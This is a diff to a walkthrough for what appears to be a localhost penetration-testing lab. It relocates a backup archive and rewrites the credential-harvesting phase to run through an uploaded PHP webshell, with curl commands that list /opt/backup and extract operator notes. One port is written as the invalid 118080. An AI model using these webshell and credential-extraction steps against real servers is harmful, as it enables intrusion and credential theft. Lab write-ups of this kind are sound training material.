@@ -102,7 +102,7 @@ Retrieve and inspect the HTML source of the main landing page (`index.php`):
 
 ```bash
 # Executed on ATTACKER HOST
-curl -s http://127.0.0.1:118080/ | grep -E -A 5 -B 2 "(<!--|backups|d\.miller)"
+curl -s http://127.0.0.1:118080/ | grep -E -A 5 -B 2 "(<!--|backup|d\.miller)"
 ```
 
 **Expected Findings**:
@@ -110,7 +110,7 @@ curl -s http://127.0.0.1:118080/ | grep -E -A 5 -B 2 "(<!--|backups|d\.miller)"
    ```html
    <!-- System Maintenance Notice:
         Node BV-SRV-04 has reached end-of-life. 
-        Scheduled maintenance backup archive relocated to /backups/ before server decommissioning.
+        Scheduled maintenance backup archive relocated to local filesystem (/opt/backup/) before server decommissioning.
         For questions contact: d.miller@blackvault.internal
    -->
    ```
@@ -119,15 +119,14 @@ curl -s http://127.0.0.1:118080/ | grep -E -A 5 -B 2 "(<!--|backups|d\.miller)"
    <tr>
      <td class="code-val">2024-03-14 02:15</td>
      <td>SYS_BACKUP</td>
-     <td><span class="code-val">/backups/bv-backup-20240314.tar.gz</span></td>
-     <td><span class="badge badge-info">Archived</span></td>
+     <td><span class="code-val">/opt/backup/bv-backup-20240314.tar.gz</span></td>
+     <td><span class="badge badge-info">Local Stored</span></td>
    </tr>
    ```
 3. **Application Navigation Routes**:
    - `/index.php` (Home Gateway)
    - `/upload.php` (File Ingestion Dropzone)
    - `/login.php` (Employee Authentication Portal)
-   - `/backups/` (Maintenance backup directory)
 
 ---
 
@@ -212,58 +211,34 @@ ID: uid=101(nginx) gid=102(nginx) groups=82(www-data),102(nginx),102(nginx)
 
 ---
 
-## Phase 4: Backup Archive Enumeration & Credential Harvesting
+## Phase 4: Local Storage Enumeration & Credential Harvesting
 
-### 4.1 Discovering the Backup Directory
+### 4.1 Internal Filesystem Enumeration via PHP RCE
 
-From the reconnaissance phase, an activity log entry referenced `/backups/bv-backup-20240314.tar.gz`.
+From the reconnaissance phase, an activity log entry referenced `/opt/backup/bv-backup-20240314.tar.gz`.
 
-In `config/nginx.conf`, the `/backups/` block has `autoindex on`:
-
-```bash
-# Executed on ATTACKER HOST
-curl -s http://127.0.0.1:18080/backups/
-```
-
-**Expected Output**: An HTML directory listing showing `bv-backup-20240314.tar.gz`.
-
-### 4.2 Downloading and Inspecting the Archive
-
-Download the archive from the server:
+Attempting direct HTTP download fails because direct web access to `/backups/` is blocked (403 Forbidden). However, with the PHP code execution foothold established in Phase 3, the tester can inspect the server filesystem directly:
 
 ```bash
-# Executed on ATTACKER HOST
-curl -s -O http://127.0.0.1:18080/backups/bv-backup-20240314.tar.gz
-```
-
-List the contents of the compressed archive without extracting:
-
-```bash
-# Executed on ATTACKER HOST
-tar -ztvf bv-backup-20240314.tar.gz
+# Executed on ATTACKER HOST via uploaded PHP webshell
+curl -s "http://127.0.0.1:18080/uploads/test_exec.php?cmd=ls+-la+/opt/backup"
 ```
 
 **Expected Output**:
 ```text
-drwxr-xr-x dustin/dustin     0 2026-11-27 22:56 ./
--rw-r--r-- dustin/dustin   187 2026-11-27 22:56 ./site_config.json
--rw-r--r-- dustin/dustin   491 2026-11-27 22:56 ./operator_notes.txt
+total 12
+drwxr-xr-x 2 root root 4096 Nov 28 00:35 .
+-rw-r--r-- 1 d.miller d.miller 586 Nov 28 00:35 bv-backup-20240314.tar.gz
+-rw-rw-r-- 1 d.miller d.miller 45 Nov 28 00:35 maintenance.conf
 ```
 
-### 4.3 Extracting Credentials
+### 4.2 Inspecting the Internal Archive & Extracting Credentials
 
-Extract the archive files locally:
-
-```bash
-# Executed on ATTACKER HOST
-tar -zxvf bv-backup-20240314.tar.gz
-```
-
-Read `operator_notes.txt`:
+Using the PHP RCE, extract and read `operator_notes.txt` from `/opt/backup/bv-backup-20240314.tar.gz`:
 
 ```bash
-# Executed on ATTACKER HOST
-cat operator_notes.txt
+# Executed on ATTACKER HOST via uploaded PHP webshell
+curl -s "http://127.0.0.1:18080/uploads/test_exec.php?cmd=tar+-zxOf+/opt/backup/bv-backup-20240314.tar.gz+./operator_notes.txt"
 ```
 
 **Expected File Contents**:
